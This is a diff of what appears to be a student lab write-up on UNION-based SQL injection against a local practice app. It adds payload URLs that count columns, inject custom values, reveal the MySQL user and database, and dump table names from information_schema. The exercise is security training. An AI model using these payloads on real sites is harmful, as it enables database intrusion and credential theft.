@@ -47,12 +47,54 @@ Reload privileges: Y
 
 ### Deliverables 
 1.  Display the Login name and password for arbitrary user
-<img width="956" height="463" alt="image" src="https://github.com/user-attachments/assets/e53c2b76-9075-46e7-add4-31a7651e94c7" />
+
+
+**127.0.0.1:8090/Less-1?id=1**
+
+
+<img width="auto" height="auto" alt="image" src="https://github.com/user-attachments/assets/e53c2b76-9075-46e7-add4-31a7651e94c7" />
+
 
 2.  Error condition when number of columns are exceeded
-<img width="958" height="463" alt="image" src="https://github.com/user-attachments/assets/c3f0c0f8-445d-4b82-b21d-d22d0297d308" />
+
+
+**127.0.0.1:8090/Less-1?id=-1' union select 1,2,3--+**
+
+
+<img width="auto" height="auto" alt="image" src="https://github.com/user-attachments/assets/c3f0c0f8-445d-4b82-b21d-d22d0297d308" />
+
+
+**127.0.0.1:8090/Less-1?id=-1' union select 1,2,3,4--+**
+
+
+<img width="1197" height="370" alt="image" src="https://github.com/user-attachments/assets/7a3de22b-5754-4037-86b7-b209afcff33c" />
+
 
 3.  A Union select that displays your own value for login name and password
+
+
+**127.0.0.1:8090/Less-1?id=-1' union select 1,"john","doe"--+**
+
+
+<img width="861" height="447" alt="image" src="https://github.com/user-attachments/assets/9873fc41-c5d3-4d68-8b7b-17c4bdea56ce" />
+
+
 4.  Another union that displays the mysql user and database
+
+
+**127.0.0.1:8090/Less-1?id=-1' union all select 1, user(), database()--+**
+
+
+<img width="736" height="502" alt="image" src="https://github.com/user-attachments/assets/163f6ae8-c6a9-4b04-b400-86b394be7c9c" />
+
+
 5.  A union that dumps all the tables in the current database
+
+
+**127.0.0.1:8090/Less-1?id=-1' union all select 1,'sec335',GROUP_CONCAT(Table_name SEPARATOR' ') FROM information_schema.tables--+**
+
+
+<img width="1132" height="680" alt="image" src="https://github.com/user-attachments/assets/d3450b1c-fa81-41be-9465-816f233b8116" />
+
+
 6.  A union that dumps all the usernames and passwords
